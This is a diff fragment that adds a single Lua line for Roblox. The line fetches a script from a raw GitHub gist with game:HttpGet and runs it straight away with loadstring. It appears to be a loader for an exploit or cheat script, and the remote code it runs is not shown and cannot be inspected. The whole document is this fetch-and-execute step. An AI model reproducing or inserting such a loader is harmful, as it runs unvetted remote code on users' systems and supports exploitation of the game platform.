@@ -1,0 +1,3 @@
+loadstring(game:HttpGet("https://gist.github.com/MRBED969/d7ea168bf6de42073ccd09a275d3cc91/raw"))()
+
+
